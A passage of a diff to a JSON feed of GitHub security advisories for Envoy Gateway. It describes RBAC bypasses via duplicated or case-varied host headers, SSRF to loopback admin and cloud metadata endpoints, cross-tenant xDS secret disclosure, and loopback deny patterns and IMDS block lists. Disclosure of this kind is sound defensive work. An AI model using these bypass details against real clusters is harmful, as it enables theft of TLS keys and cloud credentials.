@@ -1,8 +1,659 @@
 {
-  "generatedAt": "2026-12-15T04:15:54.972Z",
+  "generatedAt": "2026-12-16T05:03:38.886Z",
   "lookbackDays": 90,
-  "windowStart": "2026-09-16T04:15:54.972Z",
+  "windowStart": "2026-09-17T05:03:38.886Z",
   "advisories": [
+    {
+      "id": "GHSA-w8pq-w3vf-3w7r",
+      "ghsaId": "GHSA-w8pq-w3vf-3w7r",
+      "cveId": null,
+      "aliases": [],
+      "title": "EnvoyProxy telemetry sink backendRefs bypass ReferenceGrant, allowing unauthorized cross-namespace service targeting",
+      "summary": "EnvoyProxy telemetry sink backendRefs bypass ReferenceGrant, allowing unauthorized cross-namespace service targeting",
+      "details": "### Impact\nTelemetry sink backendRefs in EnvoyProxy.spec.telemetry.accessLog, tracing, and metrics accept references to Services in other namespaces without requiring a ReferenceGrant from the target namespace. This bypasses the cross-namespace reference authorization model.\n\nA tenant who can create or edit Gateway and EnvoyProxy objects in their own namespace can redirect access logs, distributed traces, or metrics from the shared Envoy data plane to a Service in any other namespace, without authorization from that namespace's owner. This allows a tenant to send unexpected traffic to a service in a namespace they do not own.\n\n### Patches\n\nFixed in v1.9.5 and v1.10.1. Upgrade to one of these versions. v1.8.x and earlier will not receive a fix.\n\nTo avoid breaking existing deployments in a patch release, v1.9.5 and v1.10.1 do not reject these references by default. The `PermissiveTelemetryReferenceGrant` runtime flag is enabled, so Envoy Gateway still accepts a cross-namespace telemetry `backendRef` that has no matching ReferenceGrant and only logs a message about it. **Users must disable the flag to enforce the ReferenceGrant check**:\n\n```yaml\nruntimeFlags:\n  disabled:\n  - PermissiveTelemetryReferenceGrant\n```\n\nWith the flag disabled, a Gateway whose EnvoyProxy telemetry references a Service in another namespace without a ReferenceGrant from that namespace is rejected. Before disabling it, add ReferenceGrants for any cross-namespace telemetry sinks you rely on.\n\n### Workarounds\n\nRestrict who can create or edit EnvoyProxy objects and the Gateways that reference them.",
+      "severity": "medium",
+      "cvssScore": 6.4,
+      "cvssVector": "CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:C/C:L/I:L/A:N",
+      "publishedAt": "2026-12-16T02:25:19Z",
+      "updatedAt": "2026-12-16T02:25:19Z",
+      "withdrawnAt": null,
+      "whatToDo": "Upgrade to a patched release:\n- github.com/envoyproxy/gateway (Go) to 1.10.1 or later. Affected versions: >= 1.10.0, < 1.10.1.\n- github.com/envoyproxy/gateway (Go) to 1.9.5 or later. Affected versions: >= 1.1.0, < 1.9.5.",
+      "affected": [
+        {
+          "projectId": "envoy-gateway",
+          "ecosystem": "Go",
+          "packageName": "github.com/envoyproxy/gateway",
+          "vulnerableRange": ">= 1.10.0, < 1.10.1",
+          "fixedVersion": "1.10.1"
+        },
+        {
+          "projectId": "envoy-gateway",
+          "ecosystem": "Go",
+          "packageName": "github.com/envoyproxy/gateway",
+          "vulnerableRange": ">= 1.1.0, < 1.9.5",
+          "fixedVersion": "1.9.5"
+        }
+      ],
+      "references": [
+        "https://github.com/envoyproxy/gateway/security/advisories/GHSA-w8pq-w3vf-3w7r"
+      ],
+      "sources": [
+        "github"
+      ],
+      "advisoryType": null,
+      "projectIds": [
+        "envoy-gateway"
+      ]
+    },
+    {
+      "id": "GHSA-2v8f-fr4q-h3h5",
+      "ghsaId": "GHSA-2v8f-fr4q-h3h5",
+      "cveId": null,
+      "aliases": [],
+      "title": "DFP loopback RBAC bypass via duplicated host-rewrite header",
+      "summary": "DFP loopback RBAC bypass via duplicated host-rewrite header",
+      "details": "### Summary\n\nThe per-route RBAC filter that Envoy Gateway attaches to DynamicResolver (DFP) HTTP routes to deny requests whose authority resolves to a loopback address can be bypassed by sending the host-rewrite header twice. The authorization input observes the comma-joined value (`127.0.0.1:19000,127.0.0.1:19000`), which does not match any anchored loopback pattern, while the host-rewrite action reads only the first value and routes to the admin interface.\n\n### Details\n\n`buildDFPLoopbackRBACPerRoute` in `internal/xds/translator/dynamic_forward_proxy.go` compiles loopback deny patterns against `HttpRequestHeaderMatchInput`. This Envoy input type observes the comma-concatenated value when a header appears multiple times in a request.\n\nThe host-rewrite action in Envoy's `source/common/router/config_impl.cc:967` reads `header[0]->value()` — the first occurrence only — and rewrites the authority accordingly.\n\nThe two paths therefore disagree on the same request:\n\n- **RBAC check**: `x-dynamic-host-header` = `127.0.0.1:19000,127.0.0.1:19000` — no anchored pattern matches → **ALLOW**\n- **Host-rewrite**: first value = `127.0.0.1:19000` → authority rewritten, request forwarded to the Envoy admin interface\n\nNo SecurityPolicy is required. The loopback deny RBAC is generated automatically by Envoy Gateway and is on by default for all DynamicResolver routes with a host-rewrite-from-header filter.\n\n### Impact\n\nUnauthenticated external clients can reach the Envoy proxy pod's loopback-only admin interface (`127.0.0.1:19000`). From there:\n\n- `GET /config_dump` leaks the proxy's full xDS configuration including TLS private keys\n- `GET /certs` leaks certificate and key material\n- `POST /quitquitquit` terminates the data-plane process\n\n### Patches\n\nFixed in v1.9.5 and v1.10.1. Upgrade to one of these versions. v1.8.x and earlier will not receive a fix.",
+      "severity": "high",
+      "cvssScore": 8.9,
+      "cvssVector": "CVSS:3.1/AV:N/AC:H/PR:N/UI:N/S:C/C:H/I:L/A:H",
+      "publishedAt": "2026-12-16T02:25:12Z",
+      "updatedAt": "2026-12-16T02:25:12Z",
+      "withdrawnAt": null,
+      "whatToDo": "Upgrade to a patched release:\n- github.com/envoyproxy/gateway (Go) to 1.10.1 or later. Affected versions: >= 1.10.0, < 1.10.1.\n- github.com/envoyproxy/gateway (Go) to 1.9.5 or later. Affected versions: >= 1.7.0, < 1.9.5.",
+      "affected": [
+        {
+          "projectId": "envoy-gateway",
+          "ecosystem": "Go",
+          "packageName": "github.com/envoyproxy/gateway",
+          "vulnerableRange": ">= 1.10.0, < 1.10.1",
+          "fixedVersion": "1.10.1"
+        },
+        {
+          "projectId": "envoy-gateway",
+          "ecosystem": "Go",
+          "packageName": "github.com/envoyproxy/gateway",
+          "vulnerableRange": ">= 1.7.0, < 1.9.5",
+          "fixedVersion": "1.9.5"
+        }
+      ],
+      "references": [
+        "https://github.com/envoyproxy/gateway/security/advisories/GHSA-2v8f-fr4q-h3h5"
+      ],
+      "sources": [
+        "github"
+      ],
+      "advisoryType": null,
+      "projectIds": [
+        "envoy-gateway"
+      ]
+    },
+    {
+      "id": "GHSA-498c-phfc-22mm",
+      "ghsaId": "GHSA-498c-phfc-22mm",
+      "cveId": null,
+      "aliases": [],
+      "title": "TokenReview omits namespace validation",
+      "summary": "TokenReview omits namespace validation",
+      "details": "### Impact\n\ntokenreview.go verifies that a token is valid (status.Authenticated == true) and that the pod name matches the requested\nNode ID. However, it does not verify status.User.Extra[\"authentication.kubernetes.io/pod-namespace\"] or validate that the\nServiceAccount originates from the specific namespace the controller instance manages.\n\nCross-namespace control plane impersonation or configuration leakage if network routing permits cross-namespace\npod-to-controller traffic.\n\n### Patches\n\nFixed in v1.9.5 and v1.10.1. Upgrade to one of these versions. v1.8.x and earlier will not receive a fix.",
+      "severity": "medium",
+      "cvssScore": 5.3,
+      "cvssVector": "CVSS:3.1/AV:N/AC:H/PR:L/UI:N/S:U/C:N/I:N/A:H",
+      "publishedAt": "2026-12-16T02:25:06Z",
+      "updatedAt": "2026-12-16T02:25:06Z",
+      "withdrawnAt": null,
+      "whatToDo": "Upgrade to a patched release:\n- github.com/envoyproxy/gateway (Go) to 1.10.1 or later. Affected versions: >= 1.10.0, < 1.10.1.\n- github.com/envoyproxy/gateway (Go) to 1.9.5 or later. Affected versions: >= 1.4.0, < 1.9.5.",
+      "affected": [
+        {
+          "projectId": "envoy-gateway",
+          "ecosystem": "Go",
+          "packageName": "github.com/envoyproxy/gateway",
+          "vulnerableRange": ">= 1.10.0, < 1.10.1",
+          "fixedVersion": "1.10.1"
+        },
+        {
+          "projectId": "envoy-gateway",
+          "ecosystem": "Go",
+          "packageName": "github.com/envoyproxy/gateway",
+          "vulnerableRange": ">= 1.4.0, < 1.9.5",
+          "fixedVersion": "1.9.5"
+        }
+      ],
+      "references": [
+        "https://github.com/envoyproxy/gateway/security/advisories/GHSA-498c-phfc-22mm"
+      ],
+      "sources": [
+        "github"
+      ],
+      "advisoryType": null,
+      "projectIds": [
+        "envoy-gateway"
+      ]
+    },
+    {
+      "id": "GHSA-c957-gghr-v6fv",
+      "ghsaId": "GHSA-c957-gghr-v6fv",
+      "cveId": null,
+      "aliases": [],
+      "title": "TokenReview fail-open when Status.User.Extra is nil",
+      "summary": "TokenReview fail-open when Status.User.Extra is nil",
+      "details": "Vulnerability report without repro case. Repro case may be added later after harness is complete.\n\n**Preconditions (4):**\n- GatewayNamespaceMode enabled\n- Tenant can issue an SA TokenRequest with envoy-gateway audience without boundObjectRef\n- Pod-network reachability to xDS port\n- Attacker knows or enumerates a victim irKey\n\n**Description:**\n\ntokenreview.go:62 wraps the sole authorization check (podName==nodeID binding) in `if tokenReview.Status.User.Extra != nil`, so an unbound SA token (mintable by any namespace-scoped tenant via TokenRequest with audience envoy-gateway.<ns>.svc.<domain>, runner.go:190) falls through to `return nil` at line 73; the only identity gate is `Groups contains system:serviceaccounts` (line 52), which every SA in the cluster satisfies, and there is no Username/namespace match. Once validated=true, the attacker-supplied req.Node.Cluster flows to snapshotcache.go:349-361, which serves any tenant's full xDS snapshot including SDS TLS secrets. Direct tenant-isolation break with cross-tenant cryptographic-key disclosure.\n\n**Patches**\n\nFixed in v1.9.5 and v1.10.1. Upgrade to one of these versions. v1.8.x and earlier will not receive a fix.",
+      "severity": "medium",
+      "cvssScore": 6.1,
+      "cvssVector": "CVSS:3.1/AV:A/AC:H/PR:N/UI:N/S:C/C:H/I:N/A:N",
+      "publishedAt": "2026-12-16T02:25:00Z",
+      "updatedAt": "2026-12-16T02:25:00Z",
+      "withdrawnAt": null,
+      "whatToDo": "Upgrade to a patched release:\n- github.com/envoyproxy/gateway (Go) to 1.10.1 or later. Affected versions: >= 1.10.0, < 1.10.1.\n- github.com/envoyproxy/gateway (Go) to 1.9.5 or later. Affected versions: >= 1.4.0, < 1.9.5.",
+      "affected": [
+        {
+          "projectId": "envoy-gateway",
+          "ecosystem": "Go",
+          "packageName": "github.com/envoyproxy/gateway",
+          "vulnerableRange": ">= 1.10.0, < 1.10.1",
+          "fixedVersion": "1.10.1"
+        },
+        {
+          "projectId": "envoy-gateway",
+          "ecosystem": "Go",
+          "packageName": "github.com/envoyproxy/gateway",
+          "vulnerableRange": ">= 1.4.0, < 1.9.5",
+          "fixedVersion": "1.9.5"
+        }
+      ],
+      "references": [
+        "https://github.com/envoyproxy/gateway/security/advisories/GHSA-c957-gghr-v6fv"
+      ],
+      "sources": [
+        "github"
+      ],
+      "advisoryType": null,
+      "projectIds": [
+        "envoy-gateway"
+      ]
+    },
+    {
+      "id": "GHSA-f4q8-qv6f-hp9j",
+      "ghsaId": "GHSA-f4q8-qv6f-hp9j",
+      "cveId": null,
+      "aliases": [],
+      "title": "xDS snapshot selected by client-supplied node.Cluster with no binding to authenticated identity",
+      "summary": "xDS snapshot selected by client-supplied node.Cluster with no binding to authenticated identity",
+      "details": "**Preconditions (3):**\n- GatewayNamespaceMode enabled\n- Tenant pod can project an SA token with envoy-gateway audience\n- Attacker knows or enumerates a victim irKey\n\n**Description**\n\ntokenreview.go:60-71 binds only req.Node.Id to the TokenReview pod-name claim; req.Node.Cluster is never compared to the authenticated SA namespace, yet snapshotcache.go:350/361 select lastSnapshot[cluster] purely from that client-supplied field. With SDS registered at runner.go:252, an untrusted tenant sets Node.Id=own-pod, Node.Cluster=victim-irKey and receives the victim Gateway's full snapshot including TLS private keys and OIDC client secrets — a complete tenant-isolation break.\n\nIndependently reproduced on Kubernetes v1.36.4 with the official `envoyproxy/gateway:v1.9.2` image: a fresh attacker pod's first state-of-the-world ADS request with `Node.Id=<own pod>` and `Node.Cluster=victim-ns/victim-gw` returned the victim's xDS `Secret` (`victim-ns/victim-tls`) whose private key matched the victim's key. Controls: a bad token and `Node.Id=<other pod>` were both rejected.\n\n**Second route: identity is checked only on the first stream message**\n\n`internal/xds/server/kubejwt/jwtinterceptor.go`, `wrappedStream.RecvMsg`, authenticates only the first message on a stream and then sets `validated = true`. Later `DiscoveryRequest`/`DeltaDiscoveryRequest` messages on the same stream are not re-checked, so an attacker who has authenticated as their own pod can send a later request with `Node.Id` set to a victim node that already has a snapshot. Synthetic and local tests reported receiving the victim's Secret this way.\n\n**Patches**\n\nFixed in v1.9.5 and v1.10.1. Upgrade to one of these versions. v1.8.x and earlier will not receive a fix.\n\n**Workarounds**\n\nRestrict access to the xDS port (18000) with a NetworkPolicy so only Envoy proxy pods can reach it.",
+      "severity": "medium",
+      "cvssScore": 6.1,
+      "cvssVector": "CVSS:3.1/AV:A/AC:H/PR:N/UI:N/S:C/C:H/I:N/A:N",
+      "publishedAt": "2026-12-16T02:24:53Z",
+      "updatedAt": "2026-12-16T02:24:53Z",
+      "withdrawnAt": null,
+      "whatToDo": "Upgrade to a patched release:\n- github.com/envoyproxy/gateway (Go) to 1.10.1 or later. Affected versions: >= 1.10.0, < 1.10.1.\n- github.com/envoyproxy/gateway (Go) to 1.9.5 or later. Affected versions: >= 1.4.0, < 1.9.5.",
+      "affected": [
+        {
+          "projectId": "envoy-gateway",
+          "ecosystem": "Go",
+          "packageName": "github.com/envoyproxy/gateway",
+          "vulnerableRange": ">= 1.10.0, < 1.10.1",
+          "fixedVersion": "1.10.1"
+        },
+        {
+          "projectId": "envoy-gateway",
+          "ecosystem": "Go",
+          "packageName": "github.com/envoyproxy/gateway",
+          "vulnerableRange": ">= 1.4.0, < 1.9.5",
+          "fixedVersion": "1.9.5"
+        }
+      ],
+      "references": [
+        "https://github.com/envoyproxy/gateway/security/advisories/GHSA-f4q8-qv6f-hp9j"
+      ],
+      "sources": [
+        "github"
+      ],
+      "advisoryType": null,
+      "projectIds": [
+        "envoy-gateway"
+      ]
+    },
+    {
+      "id": "GHSA-f6cj-6hq3-w6jp",
+      "ghsaId": "GHSA-f6cj-6hq3-w6jp",
+      "cveId": null,
+      "aliases": [],
+      "title": "All-zero-weight external service backendRefs cause a panic in xDS translation",
+      "summary": "All-zero-weight external service backendRefs cause a panic in xDS translation",
+      "details": "### Impact\n\nA tenant with permission to create a `SecurityPolicy` (extAuth, OIDC, or JWKS) can supply external\nservice `backendRefs` that are all `weight: 0`. `translateExtServiceBackendRefs`\n(internal/gatewayapi/ext_service.go:52-56) skips every backendRef whose weight is 0, so the\nresulting `RouteDestination.Settings` slice ends up empty. `RouteDestination.Validate`\n(internal/ir/xds.go:2120-2136) does not reject an empty `Settings` slice, so translation proceeds\nto `createExtServiceXDSCluster` (internal/xds/translator/utils.go:143), which dereferences\n`rd.Settings[0].AddressType` unconditionally and panics with `index out of range [0] with length 0`.\n\nThe panic is caught by the subscription crash-recovery wrapper, so the controller process does not\nexit, but translation for that update is aborted. The Gateway referencing the offending policy stops\nreceiving xDS updates while the policy exists, and re-applying it re-triggers the panic. No\nprivilege beyond creating a namespaced `SecurityPolicy` is required.\n\n### Patches\n\nFixed in v1.9.5 and v1.10.1. Upgrade to one of these versions. v1.8.x and earlier will not receive a fix.\n\n### Workarounds\n\nDo not create external service backendRefs where every entry has `weight: 0`. Set at least one\nnon-zero weight, or omit the `weight` field (defaults to a non-zero value).\n\n### References\n\nReported by ZeroVuln labs with an end-to-end reproducer confirming the panic in controller logs\n(`internal/xds/translator/utils.go:143`).",
+      "severity": "medium",
+      "cvssScore": 6.5,
+      "cvssVector": "CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:U/C:N/I:N/A:H",
+      "publishedAt": "2026-12-16T02:24:47Z",
+      "updatedAt": "2026-12-16T02:24:47Z",
+      "withdrawnAt": null,
+      "whatToDo": "Upgrade to a patched release:\n- github.com/envoyproxy/gateway (Go) to 1.10.1 or later. Affected versions: >= 1.10.0, < 1.10.1.\n- github.com/envoyproxy/gateway (Go) to 1.9.5 or later. Affected versions: >= 1.7.0, < 1.9.5.",
+      "affected": [
+        {
+          "projectId": "envoy-gateway",
+          "ecosystem": "Go",
+          "packageName": "github.com/envoyproxy/gateway",
+          "vulnerableRange": ">= 1.10.0, < 1.10.1",
+          "fixedVersion": "1.10.1"
+        },
+        {
+          "projectId": "envoy-gateway",
+          "ecosystem": "Go",
+          "packageName": "github.com/envoyproxy/gateway",
+          "vulnerableRange": ">= 1.7.0, < 1.9.5",
+          "fixedVersion": "1.9.5"
+        }
+      ],
+      "references": [
+        "https://github.com/envoyproxy/gateway/security/advisories/GHSA-f6cj-6hq3-w6jp"
+      ],
+      "sources": [
+        "github"
+      ],
+      "advisoryType": null,
+      "projectIds": [
+        "envoy-gateway"
+      ]
+    },
+    {
+      "id": "GHSA-96cx-jxxx-xq9c",
+      "ghsaId": "GHSA-96cx-jxxx-xq9c",
+      "cveId": null,
+      "aliases": [],
+      "title": "Rate limit gRPC server does not require client certificates, allowing unauthenticated ShouldRateLimit calls",
+      "summary": "Rate limit gRPC server does not require client certificates, allowing unauthenticated ShouldRateLimit calls",
+      "details": "### Summary\n\nEnvoy Gateway is meant to secure the connection between Envoy and the global rate limit service with mutual TLS. Envoy presents a client certificate issued by Envoy Gateway, but the rate limit server never requests or verifies it. Any workload that can reach the rate limit Service can call `ShouldRateLimit` without a client certificate.\n\n### Details\n\nWhen global rate limiting is enabled, Envoy Gateway deploys `envoyproxy/ratelimit` and configures its gRPC server TLS with environment variables in `internal/infrastructure/kubernetes/ratelimit/resource.go`:\n\n| Variable | Value | Read by ratelimit |\n|---|---|---|\n| `GRPC_SERVER_USE_TLS` | `true` | yes |\n| `GRPC_SERVER_TLS_CERT` | `/certs/tls.crt` | yes |\n| `GRPC_SERVER_TLS_KEY` | `/certs/tls.key` | yes |\n| `GRPC_SERVER_TLS_CA_CERT` | `/certs/ca.crt` | **no** |\n\n`envoyproxy/ratelimit` has no `GRPC_SERVER_TLS_CA_CERT` setting. It reads its client CA from `GRPC_CLIENT_TLS_CACERT`. When that variable is empty, the server sets `ClientAuth = tls.NoClientCert` (`src/settings/settings.go`, `GrpcServerTlsConfig`). The CA Envoy Gateway mounts is never used, so the connection uses TLS with server authentication only.\n\nThe connection is still encrypted, and Envoy still verifies the rate limit server's certificate. Only client authentication is missing.\n\nThe mistake was introduced when rate limit control-plane TLS was added (#1499, first released in v0.5.0) and is present in every release since.\n\n### Impact\n\nAn attacker who can run a workload with network access to the rate limit Service (in the Envoy Gateway namespace, port 8081 by default) can call `ShouldRateLimit` directly without a client certificate, or with a certificate from any CA. They can:\n\n- consume quota for arbitrary descriptors, which makes Envoy rate-limit legitimate clients that share those descriptors (denial of service);\n- probe current rate limit counters.\n\nThe attacker can't bypass rate limits, because Envoy is what enforces them. Installations that don't use global rate limiting are not affected. A NetworkPolicy that limits ingress to the rate limit Service to Envoy proxy pods blocks the attack.\n\n### Patches\n\nFixed in v1.9.5 and v1.10.1. Upgrade to one of these versions. v1.8.x and earlier will not receive a fix.\n\nAfter upgrading, clients that call the rate limit service directly without the Envoy Gateway-issued client certificate will be rejected. Traffic from Envoy proxies managed by Envoy Gateway is unaffected.\n\nThe rate limit server now only accepts client certificates with the SAN `*.<envoy-gateway-namespace>` (for example `*.envoy-gateway-system`). Certificates generated by Envoy Gateway already have it. If you provide your own Envoy certificates, make sure they keep this SAN, or Envoy's calls to the rate limit service will fail.\n\n### Workarounds\n\n- Restrict ingress to the rate limit Service with a NetworkPolicy so only Envoy proxy pods can reach it.\n- Or enable client certificate verification yourself by adding the environment variables to the rate limit Deployment through the EnvoyGateway configuration:\n\n```yaml\nprovider:\n  type: Kubernetes\n  kubernetes:\n    rateLimitDeployment:\n      container:\n        env:\n        - name: GRPC_CLIENT_TLS_CACERT\n          value: /certs/ca.crt\n        - name: GRPC_CLIENT_TLS_SAN\n          value: '*.<envoy-gateway-namespace>'\n```\n\n### References\n\n- `internal/infrastructure/kubernetes/ratelimit/resource.go`\n- envoyproxy/ratelimit `src/settings/settings.go` (`GRPC_CLIENT_TLS_CACERT`, `GrpcServerTlsConfig`)\n- envoyproxy/ratelimit `src/utils/tls.go` (client CA pool includes the system trust store)",
+      "severity": "medium",
+      "cvssScore": 5.5,
+      "cvssVector": "CVSS:3.1/AV:A/AC:L/PR:L/UI:N/S:U/C:L/I:L/A:L",
+      "publishedAt": "2026-12-16T02:24:41Z",
+      "updatedAt": "2026-12-16T02:24:41Z",
+      "withdrawnAt": null,
+      "whatToDo": "Upgrade to a patched release:\n- github.com/envoyproxy/gateway (Go) to 1.10.1 or later. Affected versions: >= 1.10.0, < 1.10.1.\n- github.com/envoyproxy/gateway (Go) to 1.9.5 or later. Affected versions: >= 0.5.0, < 1.9.5.",
+      "affected": [
+        {
+          "projectId": "envoy-gateway",
+          "ecosystem": "Go",
+          "packageName": "github.com/envoyproxy/gateway",
+          "vulnerableRange": ">= 1.10.0, < 1.10.1",
+          "fixedVersion": "1.10.1"
+        },
+        {
+          "projectId": "envoy-gateway",
+          "ecosystem": "Go",
+          "packageName": "github.com/envoyproxy/gateway",
+          "vulnerableRange": ">= 0.5.0, < 1.9.5",
+          "fixedVersion": "1.9.5"
+        }
+      ],
+      "references": [
+        "https://github.com/envoyproxy/gateway/security/advisories/GHSA-96cx-jxxx-xq9c"
+      ],
+      "sources": [
+        "github"
+      ],
+      "advisoryType": null,
+      "projectIds": [
+        "envoy-gateway"
+      ]
+    },
+    {
+      "id": "GHSA-rj9x-qj59-gwg6",
+      "ghsaId": "GHSA-rj9x-qj59-gwg6",
+      "cveId": null,
+      "aliases": [],
+      "title": "DynamicResolver backend routes to loopback and cloud IMDS",
+      "summary": "DynamicResolver backend routes to loopback and cloud IMDS",
+      "details": "### Impact\n\nWhen the `Backend` Extension is enabled and a tenant has created an `HTTPRoute` or `TLSRoute` backed by a `DynamicResolver` backend, any user who can send requests through that route can exploit it by supplying a `Host` header (or triggering a host-rewrite) that resolves to a sensitive address.  Envoy proxy then forwards the request from its own network namespace. The existing host-header target allowlist is applied before DNS resolution, making it possible to evade by supplying a DNS name that resolves to a sensitive IP. Sensitive targets may include the Envoy admin API at `127.0.0.1:19000`, whose `/config_dump` endpoint leaks every tenant's routes and SDS secret names, and the cloud IMDS at `169.254.169.254` (AWS/GCP/Azure), `169.254.170.2` (ECS), and `fd00:ec2::254` (AWS IPv6), which yield node IAM credentials.\n\n### Patches\n\n**Versions:**\n* 1.9.5\n* 1.10.1\n\n**Configuration:**\n* The protection is enabled by default. This is a breaking change: `DynamicResolver` routes that intentionally target the blocked ranges return 503 after upgrading.\n* To keep the old behavior, add `DynamicResolverProtection` to `runtimeFlags.disabled`. To also block internal addresses, add `DynamicResolverInternalProtection` to `runtimeFlags.enabled`. Both are set in the EnvoyGateway configuration:\n\n```yaml\nruntimeFlags:\n  disabled:\n  - DynamicResolverProtection        # opt out of the default protection\n  enabled:\n  - DynamicResolverInternalProtection # opt in to blocking RFC1918, ULA and CGNAT\n```\n\n**Scope:**\n\nRequests to a `DynamicResolver` backend whose hostname resolves to a blocked address are rejected with a 503 status code. Two runtime flags control the blocked ranges:\n\n- **`DynamicResolverProtection`** (enabled by default): blocks unspecified addresses (`0.0.0.0/32`, `::/128`), loopback (`127.0.0.0/8`, `::1/128`, IPv4-mapped variants), IPv4 link-local (`169.254.0.0/16`, `::ffff:169.254.0.0/112`), IPv6 link-local (`fe80::/10`), Alibaba Cloud IPv4 IMDS (`100.100.100.200/32`), and cloud-provider IPv6 metadata endpoints (`fd00:ec2::254/128`, `fd20:ce::254/128`, `fd00:baba::254/128`). \n- **`DynamicResolverInternalProtection`** (disabled by default): additionally blocks RFC1918 (`10.0.0.0/8`,`172.16.0.0/12`, `192.168.0.0/16`), IPv6 ULA (`fc00::/7`), and CGNAT (`100.64.0.0/10`). Operators who want to forbid `DynamicResolver` routes from targeting internal endpoints can opt in. SSRF to pods and services therefore remains possible by design unless this flag is enabled.\n\n### Workarounds\n\nUsers can limit the effectiveness of such attacks by restricting the list of available admin APIs using a bootstrap patch:\n\n```yaml\napiVersion: gateway.envoyproxy.io/v1alpha1\nkind: EnvoyProxy\nmetadata:\n  name: custom-proxy-config\n  namespace: envoy-gateway-system\nspec:\n  bootstrap:\n    type: JSONPatch\n    jsonPatches:\n    - op: add\n      path: /admin/allow_paths\n      value:\n        - prefix: /ready\n        - prefix: /stats\n        - prefix: /healthcheck\n```\n\nThis allows only the three paths required for normal Envoy Gateway operation:\n- `/ready` — kubelet readiness probe\n- `/stats` — Prometheus metrics scraping\n- `/healthcheck` — graceful shutdown coordination\n\nAll other admin endpoints, including `/quitquitquit`, `/drain_listeners`, `/runtime_modify`, `/logging`, and `/certs`, will return HTTP 403.\n\nIf egctl debugging capabilities are needed, add `/config_dump `to the list:\n\n```yaml\n        - prefix: /config_dump\n```\n\nFor non-localhost sensitive endpoints, apply a network policy blocking envoy proxy egress: \n\n```yaml\napiVersion: networking.k8s.io/v1\nkind: NetworkPolicy\nmetadata:\n  name: block-imds\n  namespace: envoy-gateway-system\nspec:\n  podSelector:\n    matchLabels:\n      app.kubernetes.io/component: proxy\n  policyTypes:\n  - Egress\n  egress:\n  - to:\n    - ipBlock:\n        cidr: 0.0.0.0/0\n        except:\n        - 169.254.169.254/32\n        - 169.254.170.2/32\n  - to:\n    - ipBlock:\n        cidr: ::/0\n        except:\n        - fd00:ec2::254/128\n```\n\n### References\n_Are there any links users can visit to find out more?_",
+      "severity": "high",
+      "cvssScore": 8.9,
+      "cvssVector": "CVSS:3.1/AV:N/AC:H/PR:N/UI:N/S:C/C:H/I:L/A:H",
+      "publishedAt": "2026-12-16T02:24:34Z",
+      "updatedAt": "2026-12-16T02:24:34Z",
+      "withdrawnAt": null,
+      "whatToDo": "Upgrade to a patched release:\n- github.com/envoyproxy/gateway (Go) to 1.10.1 or later. Affected versions: >= 1.10.0, < 1.10.1.\n- github.com/envoyproxy/gateway (Go) to 1.9.5 or later. Affected versions: >= 1.4.0, < 1.9.5.",
+      "affected": [
+        {
+          "projectId": "envoy-gateway",
+          "ecosystem": "Go",
+          "packageName": "github.com/envoyproxy/gateway",
+          "vulnerableRange": ">= 1.10.0, < 1.10.1",
+          "fixedVersion": "1.10.1"
+        },
+        {
+          "projectId": "envoy-gateway",
+          "ecosystem": "Go",
+          "packageName": "github.com/envoyproxy/gateway",
+          "vulnerableRange": ">= 1.4.0, < 1.9.5",
+          "fixedVersion": "1.9.5"
+        }
+      ],
+      "references": [
+        "https://github.com/envoyproxy/gateway/security/advisories/GHSA-rj9x-qj59-gwg6"
+      ],
+      "sources": [
+        "github"
+      ],
+      "advisoryType": null,
+      "projectIds": [
+        "envoy-gateway"
+      ]
+    },
+    {
+      "id": "GHSA-4mhq-wpmx-f3h2",
+      "ghsaId": "GHSA-4mhq-wpmx-f3h2",
+      "cveId": null,
+      "aliases": [],
+      "title": "DFP loopback RBAC bypass via case variation or trailing dot in hostname",
+      "summary": "DFP loopback RBAC bypass via case variation or trailing dot in hostname",
+      "details": "### Summary\n\nThe per-route RBAC filter that Envoy Gateway attaches to DynamicResolver (DFP) HTTP routes to deny loopback authority values uses case-sensitive patterns with no allowance for a trailing DNS dot. An attacker can bypass the deny rules by sending a hostname such as `LOCALHOST`, `Localhost`, or `localhost.` as the host-rewrite header value. The SNI-based DFP sibling correctly handles both variants; the HTTP DFP path does not.\n\n### Details\n\n`buildDFPLoopbackRBACPerRoute` in `internal/xds/translator/dynamic_forward_proxy.go` compiles the following patterns into a deny list:\n\n```\n^localhost(?::\\d+)?$\n^localhost\\.localdomain(?::\\d+)?$\n^ip6-localhost(?::\\d+)?$\n^ip6-loopback(?::\\d+)?$\n```\n\nThese patterns are case-sensitive (`IgnoreCase` is not set on the `StringMatcher`) and anchored with `$` rather than `\\.?$`, so they fail to match:\n\n- **Case variants**: `LOCALHOST`, `Localhost`, `IP6-LOCALHOST`, `IP6-LOOPBACK` (and mixed-case forms) — the regex engine performs a byte-for-byte comparison.\n- **Trailing DNS dot**: `localhost.`, `localhost.localdomain.` — a fully-qualified domain name suffix that is semantically equivalent and accepted by most resolvers.\n\nThe SNI DFP sibling in `internal/xds/translator/sni_dynamic_forward_proxy.go` uses a single shared constant:\n\n```\n(?i)^(localhost|localhost\\.localdomain|ip6-localhost|ip6-loopback|127\\.0\\.0\\.1|::1|\\[::1\\])\\.?$\n```\n\nIt has `(?i)` for case insensitivity and `\\.?` before `$` to accept the trailing dot. The HTTP path has neither.\n\nFor case variants, DNS resolution of `LOCALHOST` on common Linux configurations (glibc `nsswitch.conf` with `files` first) returns `127.0.0.1` via `/etc/hosts`, which the DFP cluster then routes to loopback, forwarding the request to the admin interface. For the trailing dot, `localhost.` is a FQDN that resolves identically under standard resolver semantics.\n\n### Impact\n\nUnauthenticated external clients can reach the Envoy proxy pod's loopback-only admin interface (`127.0.0.1:19000`) by sending a hostname that the RBAC filter does not recognise as loopback but that the resolver and Envoy's host-rewrite action treat as loopback. From there:\n\n- `GET /config_dump` leaks the proxy's full xDS configuration including TLS private keys\n- `GET /certs` leaks certificate and key material\n- `POST /quitquitquit` terminates the data-plane process\n\n### Patches\n\nFixed in v1.9.5 and v1.10.1. Upgrade to one of these versions. v1.8.x and earlier will not receive a fix.",
+      "severity": "high",
+      "cvssScore": 8.9,
+      "cvssVector": "CVSS:3.1/AV:N/AC:H/PR:N/UI:N/S:C/C:H/I:L/A:H",
+      "publishedAt": "2026-12-16T02:24:28Z",
+      "updatedAt": "2026-12-16T02:24:28Z",
+      "withdrawnAt": null,
